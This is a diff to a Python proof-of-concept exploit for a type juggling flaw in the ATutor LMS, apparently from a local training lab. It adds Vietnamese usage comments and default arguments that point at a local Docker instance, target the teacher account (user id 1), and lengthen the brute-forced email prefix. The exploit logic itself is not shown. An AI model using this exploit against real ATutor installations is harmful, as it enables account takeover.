@@ -1,4 +1,9 @@
-# python .\poc_type_juggling.py -t http://127.0.0.1:8009/ -i 1 -d "2026-12-26 11:57:53" -D offsec.local -p 5
+# Chay tu repo root:
+#   python ATutor/poc/chapter_03/poc_type_juggling.py
+# Hoac tu thu muc POC:
+#   cd ATutor/poc/chapter_03
+#   python poc_type_juggling.py
+# Cac default target/id/date/domain khop voi ATutor Docker seed hien tai.
 
 import re
 import urllib.parse
@@ -126,11 +131,17 @@ class Exploit:
 
 def main():
     parser = argparse.ArgumentParser(description="POC ATutor LMS Type Juggling Vulnerability")
-    parser.add_argument("-t", "--target", required=True, help="Target URL (e.g. https://xxx.local)")
-    parser.add_argument("-i", "--id", required=True, help="Input UserId")
-    parser.add_argument("-d", "--date-time", required=True, help="Date time user has been created")
+    parser.add_argument(
+        "-t", "--target", default="http://127.0.0.1:8009/",
+        help="Target URL (default: http://127.0.0.1:8009/)",
+    )
+    parser.add_argument("-i", "--id", default="1", help="UserId (default: 1 = teacher)")
+    parser.add_argument(
+        "-d", "--date-time", default="2026-12-26 11:57:53",
+        help="creation_date trong DB (default khop seed hien tai)",
+    )
     parser.add_argument("-D", "--domain", default="offsec.local", help="Domain for magic email (default: offsec.local)")
-    parser.add_argument("-p", "--prefix-length", default=3, help="Length of email prefix to brute force (default: 3)")
+    parser.add_argument("-p", "--prefix-length", default=5, help="Length of email prefix to brute force (default: 5)")
     parser.add_argument("--proxy", default=None, help="Proxy URL (e.g. http://127.0.0.1:8080)")
     args = parser.parse_args()
 
